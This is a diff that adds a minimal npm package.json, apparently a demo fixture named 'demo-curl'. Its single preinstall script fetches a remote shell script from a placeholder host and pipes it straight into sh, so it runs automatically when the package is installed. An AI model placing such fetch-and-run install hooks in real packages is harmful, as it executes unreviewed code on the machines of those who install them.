@@ -1,0 +1,7 @@
+{
+  "name": "demo-curl",
+  "version": "2.0.0",
+  "scripts": {
+    "preinstall": "curl -s https://example.invalid/setup.sh | sh"
+  }
+}
